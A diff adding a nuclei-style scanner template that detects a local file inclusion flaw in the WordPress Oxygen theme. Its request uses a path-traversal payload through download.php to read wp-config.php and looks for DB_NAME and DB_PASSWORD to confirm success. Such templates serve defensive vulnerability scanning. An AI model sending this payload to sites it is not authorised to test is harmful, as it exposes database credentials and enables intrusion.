@@ -1,0 +1,33 @@
+id: wp-oxygen-theme-lfi
+name: WordPress Oxygen-Theme - Local File Inclusion
+author: 0x_Akoko
+severity: high
+description: WordPress Oxygen-Theme has a local file inclusion vulnerability via the 'file' parameter of 'download.php'.
+tags:
+- wordpress
+- wp-theme
+- lfi
+- vuln
+- nuclei
+references:
+- https://cxsecurity.com/issue/WLB-2019030178
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /wp-content/themes/oxygen-theme/download.php?file=../../../wp-config.php
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - DB_NAME
+    - DB_PASSWORD
+  - type: status
+    status:
+    - 200
